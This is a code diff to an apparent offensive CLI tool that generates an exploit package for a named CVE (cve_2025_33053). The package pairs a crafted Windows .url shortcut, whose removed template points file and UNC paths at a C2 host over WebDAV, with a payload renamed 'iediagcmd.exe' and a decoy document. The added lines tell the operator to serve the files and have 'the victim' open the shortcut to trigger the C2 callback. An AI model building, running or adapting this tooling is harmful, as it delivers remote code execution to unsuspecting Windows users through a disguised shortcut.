@@ -10,6 +10,7 @@ from shutil import copyfile
 # Assuming other modules are in the same directory or PYTHONPATH
 from webdav_security_tester import WebDAVSecurityTester
 from webdav_server import DAVServer
+from url_payload_generator import URLPayloadGenerator
 
 # Setup basic logging for the CLI tool itself.
 logging.basicConfig(level=logging.INFO, format='%(asctime)s - [%(levelname)s] %(name)s (CLI): %(message)s')
@@ -24,12 +25,13 @@ def generate_attack_package(p_path, d_path, c2_url):
     webdav_reports_path = os.path.join("webdav_root", "reports")
     os.makedirs(webdav_reports_path, exist_ok=True)
 
-    url_content = f"""
-[InternetShortcut]
-URL=file:///\\{c2_url}\\reports\\{os.path.basename(d_path)}
-WorkingDirectory=\\\\{c2_url}\\reports\\
-IconFile=\\\\{c2_url}\\reports\\icon.ico
-"""
+    # Use the new URLPayloadGenerator to create the .url file
+    url_generator = URLPayloadGenerator(config={'output_dir': '.'})
+    url_file_path = url_generator.generate(
+        'cve_2025_33053',
+        params={'c2_url': c2_url, 'decoy_path': d_path}
+    )
+
     try:
         # Copy and rename payload
         payload_dest = os.path.join(webdav_reports_path, "iediagcmd.exe")
@@ -40,15 +42,14 @@ IconFile=\\\\{c2_url}\\reports\\icon.ico
         decoy_dest = os.path.join(webdav_reports_path, decoy_filename)
         copyfile(d_path, decoy_dest)
 
-        # Create the .url file
-        url_file_path = "LAUNCH_ME.url"
-        with open(url_file_path, "w") as f:
-            f.write(textwrap.dedent(url_content))
-
         print("\n[+] Package generated successfully.")
         print(f"    - Payload and decoy copied to: {webdav_reports_path}")
         print(f"    - Shortcut created at: {os.path.abspath(url_file_path)}")
         print("\n[!] Run 'python ewt_cli.py serve --tls' to host the files.")
+
+        # Instruct on how to observe C2 callback
+        print("\n[*] To observe the C2 callback, start the WebDAV server and have the victim open the generated '.url' file.")
+        print("[*] The server will log the request for the payload.")
 
     except FileNotFoundError as e:
         logger.error(f"File not found during package generation: {e}. Please check your paths.")
